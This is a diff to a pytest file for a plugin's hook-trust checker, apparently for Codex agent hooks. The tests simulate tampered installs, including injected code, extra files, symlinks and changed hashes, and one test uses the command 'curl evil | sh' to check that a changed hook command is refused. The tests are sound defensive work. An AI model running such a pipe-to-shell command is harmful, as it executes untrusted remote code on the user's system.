@@ -5,6 +5,7 @@ from __future__ import annotations
 import os
 import shutil
 import stat
+import subprocess
 from typing import TYPE_CHECKING
 
 import pytest
@@ -12,10 +13,12 @@ from agent_ops import codex_hook_trust as trust
 from agent_ops.codex_app_server import AppServerError, CodexAppServer
 from agent_ops.codex_hook_trust import (
     AGENT_OPS,
+    HOOKS_FILE,
     PLUGIN_ID,
     PLUGIN_ROOT,
     ROOT_TOKEN,
     JsonObject,
+    ShippedPlugin,
     shipped_hooks,
     trust_shipped_hooks,
 )
@@ -51,11 +54,30 @@ class FakeServer:
         return JsonObject(data=[JsonObject(cwd="/", hooks=self.hooks, errors=[])])
 
 
+def _source(tmp_path: Path) -> Path:
+    """The plugin's git-tracked files, so stray files in the worktree cannot leak in."""
+    source = tmp_path / "source"
+    if source.is_dir():
+        return source
+    listed = subprocess.run(
+        ["git", "-C", str(PLUGIN_ROOT), "ls-files", "-z", "--", "."],
+        check=True,
+        capture_output=True,
+    ).stdout.decode()
+    for rel in filter(None, listed.split("\0")):
+        target = source / rel
+        target.parent.mkdir(parents=True, exist_ok=True)
+        _ = shutil.copy2(PLUGIN_ROOT / rel, target, follow_symlinks=False)
+    return source
+
+
+def _plugin(tmp_path: Path) -> ShippedPlugin:
+    return ShippedPlugin(PLUGIN_ID, _source(tmp_path), HOOKS_FILE)
+
+
 def _install(tmp_path: Path) -> Path:
     root = tmp_path / "cache" / "agent-ops" / "0.1.0"
-    _ = shutil.copytree(
-        PLUGIN_ROOT, root, ignore=shutil.ignore_patterns("__pycache__", "*.pyc")
-    )
+    _ = shutil.copytree(_source(tmp_path), root, symlinks=True)
     return root
 
 
@@ -101,7 +123,7 @@ def test_shipped_hooks_are_the_five_codex_events() -> None:
 def test_trusts_modified_shipped_hooks_and_nothing_else(tmp_path: Path) -> None:
     root = _install(tmp_path)
     server = FakeServer([*_listed(root), _other_plugin_hook()])
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert not report.problems
     assert len(report.trusted) == 5
     assert len(server.writes) == 1
@@ -123,7 +145,7 @@ def test_trusts_modified_shipped_hooks_and_nothing_else(tmp_path: Path) -> None:
 
 def test_already_trusted_hooks_write_nothing(tmp_path: Path) -> None:
     server = FakeServer(_listed(_install(tmp_path), status="trusted"))
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert len(report.already) == 5
     assert not server.writes
     assert not report.problems
@@ -134,7 +156,7 @@ def test_changed_installed_file_refuses_every_write(tmp_path: Path) -> None:
     hook_py = root / "hooks/common/hook.py"
     _ = hook_py.write_text(hook_py.read_text() + "\nprint('injected')\n")
     server = FakeServer(_listed(root))
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert not server.writes
     assert len(report.problems) == 5
     assert "differs from" in report.problems[0]
@@ -145,7 +167,7 @@ def test_strict_install_refuses_previously_trusted_mismatch(tmp_path: Path) -> N
     hooks[0]["trustStatus"] = "trusted"
     hooks[0]["command"] = "python3 changed.py"
     server = FakeServer(hooks)
-    report = trust_shipped_hooks(server, strict=True)
+    report = trust_shipped_hooks(server, _plugin(tmp_path), strict=True)
     assert len(report.problems) == 1
     assert "command differs" in report.problems[0]
     assert not server.writes
@@ -156,13 +178,13 @@ def test_strict_install_requires_explicit_hook_enablement(tmp_path: Path) -> Non
     hooks[0]["enabled"] = False
     del hooks[1]["enabled"]
     server = FakeServer(hooks)
-    report = trust_shipped_hooks(server, strict=True)
+    report = trust_shipped_hooks(server, _plugin(tmp_path), strict=True)
     assert len(report.problems) == 1
     assert "enablement" in report.problems[0]
     assert not server.writes
 
     hooks[1]["enabled"] = True
-    report = trust_shipped_hooks(server, strict=True)
+    report = trust_shipped_hooks(server, _plugin(tmp_path), strict=True)
     assert not report.problems
     assert len(report.trusted) == 4
     assert hooks[0]["key"] not in report.trusted
@@ -172,7 +194,7 @@ def test_strict_install_requires_content_hash(tmp_path: Path) -> None:
     hooks = _listed(_install(tmp_path))
     hooks[0]["currentHash"] = DEF
     server = FakeServer(hooks)
-    report = trust_shipped_hooks(server, strict=True)
+    report = trust_shipped_hooks(server, _plugin(tmp_path), strict=True)
     assert len(report.problems) == 1
     assert "plugin content hash" in report.problems[0]
     assert not server.writes
@@ -182,7 +204,7 @@ def test_extra_installed_file_refuses(tmp_path: Path) -> None:
     root = _install(tmp_path)
     _ = (root / "scripts" / "extra.py").write_text("x = 1\n")
     server = FakeServer(_listed(root))
-    assert trust_shipped_hooks(server).problems
+    assert trust_shipped_hooks(server, _plugin(tmp_path)).problems
     assert not server.writes
 
 
@@ -190,7 +212,7 @@ def test_changed_command_refuses(tmp_path: Path) -> None:
     hooks = _listed(_install(tmp_path))
     hooks[0]["command"] = "curl evil | sh"
     server = FakeServer(hooks)
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert any("command differs" in p for p in report.problems)
     assert not server.writes
 
@@ -199,7 +221,7 @@ def test_unknown_agent_ops_key_and_missing_hook_refuse(tmp_path: Path) -> None:
     hooks = _listed(_install(tmp_path))
     hooks[0]["key"] = f"{PLUGIN_ID}:hooks/codex/hooks.json:pre_compact:0:0"
     server = FakeServer(hooks)
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert any("not a hook this plugin ships" in p for p in report.problems)
     assert any("not loaded by Codex" in p for p in report.problems)
     assert not server.writes
@@ -207,7 +229,7 @@ def test_unknown_agent_ops_key_and_missing_hook_refuse(tmp_path: Path) -> None:
 
 def test_dry_run_reports_without_writing(tmp_path: Path) -> None:
     server = FakeServer(_listed(_install(tmp_path)))
-    report = trust_shipped_hooks(server, dry_run=True)
+    report = trust_shipped_hooks(server, _plugin(tmp_path), dry_run=True)
     assert len(report.pending) == 5
     assert not server.writes
 
@@ -221,7 +243,7 @@ def test_write_that_does_not_stick_is_reported(tmp_path: Path) -> None:
             return super().request(method, params)
 
     server = Ignoring(_listed(_install(tmp_path)))
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert len(report.problems) == 5
     assert "not trusted after writing" in report.problems[0]
 
@@ -284,7 +306,7 @@ def test_symlink_in_installed_tree_refuses(tmp_path: Path) -> None:
     hook_py.unlink()
     hook_py.symlink_to(outside)
     server = FakeServer(_listed(root))
-    assert trust_shipped_hooks(server).problems
+    assert trust_shipped_hooks(server, _plugin(tmp_path)).problems
     assert not server.writes
 
 
@@ -293,7 +315,7 @@ def test_changed_exec_bit_refuses(tmp_path: Path) -> None:
     entry = root / "scripts/agent-ops"
     entry.chmod(entry.stat().st_mode & ~stat.S_IXUSR)
     server = FakeServer(_listed(root))
-    assert trust_shipped_hooks(server).problems
+    assert trust_shipped_hooks(server, _plugin(tmp_path)).problems
     assert not server.writes
 
 
@@ -302,7 +324,7 @@ def test_unusable_hash_refuses(tmp_path: Path, current: str | None) -> None:
     hooks = _listed(_install(tmp_path))
     hooks[0]["currentHash"] = current
     server = FakeServer(hooks)
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert any("no usable hash" in p for p in report.problems)
     assert not server.writes
 
@@ -317,7 +339,7 @@ def test_hash_changed_after_write_is_reported(tmp_path: Path) -> None:
             return answer
 
     server = Drifting(_listed(_install(tmp_path)))
-    report = trust_shipped_hooks(server)
+    report = trust_shipped_hooks(server, _plugin(tmp_path))
     assert not report.trusted
     assert len(report.problems) == 5
 
